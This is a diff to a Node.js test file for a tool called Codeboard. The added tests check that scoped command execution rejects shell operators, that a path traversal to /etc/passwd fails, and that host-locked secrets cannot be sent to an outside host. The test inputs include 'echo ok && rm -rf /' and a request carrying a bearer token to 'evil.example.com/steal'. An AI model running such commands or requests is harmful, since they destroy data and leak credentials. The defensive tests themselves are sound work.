@@ -85,10 +85,67 @@ test('board storage: repo-backed .codeboard/ folder, elements, assets, scoped fs
     assert.equal(listing[0].name, 'l1.json')
     assert.throws(() => ops.elementFs({ projectId: 'my-game', op: 'read', relPath: '../../etc/passwd' }), /escapes/)
 
-    // Scoped script execution runs inside repoDir.
-    const execRes = await ops.elementExec({ projectId: 'my-game', command: 'echo ok-exec' })
+    // Scoped argv-only script execution runs inside repoDir and rejects shell metacharacters.
+    const execRes = await ops.elementExec({ projectId: 'my-game', command: 'echo', args: ['ok-exec'] })
     assert.equal(execRes.code, 0)
     assert.match(execRes.stdout, /ok-exec/)
+    assert.throws(
+      () => ops.elementExec({ projectId: 'my-game', command: 'echo ok && rm -rf /' }),
+      /Shell operators are not allowed/,
+    )
+
+    // Host-locked secrets store never leaks secret values in list, and proxyFetch enforces host binding + allowlist.
+    ops.secretsSet({ projectId: 'my-game', name: 'MY_API_TOKEN', value: 'super-secret-123', host: '127.0.0.1' })
+    const secList = ops.secretsList({ projectId: 'my-game' })
+    assert.equal(secList.length, 1)
+    assert.equal(secList[0].name, 'MY_API_TOKEN')
+    assert.equal(secList[0].host, '127.0.0.1')
+    assert.equal('value' in secList[0], false)
+
+    await assert.rejects(
+      () =>
+        ops.proxyFetch({
+          url: 'https://evil.example.com/steal',
+          headers: { Authorization: 'Bearer {{secret:MY_API_TOKEN}}' },
+          projectId: 'my-game',
+        }),
+      /bound to "127.0.0.1"/,
+    )
+    await assert.rejects(
+      () =>
+        ops.proxyFetch({
+          url: 'https://other.example.com/data',
+          allowedHosts: ['api.linear.app'],
+          projectId: 'my-game',
+        }),
+      /not declared in the panel manifest/,
+    )
+
+    // Start a tiny local HTTP server to verify {{secret:MY_API_TOKEN}} is substituted when host matches.
+    const http = require('node:http')
+    let seenAuth = ''
+    const srv = http.createServer((req, res) => {
+      seenAuth = String(req.headers.authorization || '')
+      res.writeHead(200, { 'content-type': 'text/plain' })
+      res.end('ok')
+    })
+    await new Promise((r) => srv.listen(0, '127.0.0.1', r))
+    try {
+      const port = srv.address().port
+      const fetched = await ops.proxyFetch({
+        url: `http://127.0.0.1:${port}/ping`,
+        headers: { Authorization: 'Bearer {{secret:MY_API_TOKEN}}' },
+        projectId: 'my-game',
+        allowedHosts: ['127.0.0.1'],
+      })
+      assert.equal(fetched.ok, true)
+      assert.equal(seenAuth, 'Bearer super-secret-123')
+    } finally {
+      srv.close()
+    }
+
+    ops.secretsDelete({ projectId: 'my-game', name: 'MY_API_TOKEN' })
+    assert.equal(ops.secretsList({ projectId: 'my-game' }).length, 0)
 
     // Removing a repo-backed project from Codeboard NEVER deletes the repo or .codeboard/.
     ops.delete({ projectId: 'my-game' })
